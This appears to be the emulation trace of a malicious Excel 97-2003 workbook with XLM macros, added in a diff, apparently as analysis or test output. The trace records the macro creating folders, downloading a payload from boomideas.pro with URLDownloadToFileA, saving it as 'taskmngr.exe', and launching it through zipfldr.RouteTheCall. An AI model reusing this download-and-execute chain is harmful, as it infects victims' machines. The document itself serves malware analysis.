@@ -1,0 +1,15 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Mg!A1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Mg!A1
+XLM:A17                                          , HostAction        , REGISTER(B16,B17,B18,B19,,1,9)
+XLM:A18                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\rWSkIGN\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\rWSkIGN\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A19                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\rWSkIGN\repceodk\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\rWSkIGN\repceodk\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A20                                          , HostAction        , REGISTER(B32&B33&B34&B26,B32&B33&B34&B29&B30&B31,B20,B21,,1,9)
+XLM:A21                                          , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCJJ",0,"https://boomideas.pro/ds/809382.yas","C:\rWSkIGN\repceodk\taskmngr.exe",1,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://boomideas.pro/ds/809382.yas","C:\rWSkIGN\repceodk\taskmngr.exe",1,0) -> 0 [PartialEvaluation]
+XLM:A22                                          , HostAction        , REGISTER(B25,B35&B36&B37&B38,B27,B28,,1,9)
+XLM:A23                                          , HostAction        , CALL("zipfldr","RouteTheCall","JJCCCJ",0,"IFrGHefu","C:\rWSkIGN\repceodk\taskmngr.exe","",0)
+WINRT                                            , CallDLL           , zipfldr.RouteTheCall(0,"IFrGHefu","C:\rWSkIGN\repceodk\taskmngr.exe","",0) -> 0 [PartialEvaluation]
+XLM:A29                                          , End               , HALT()
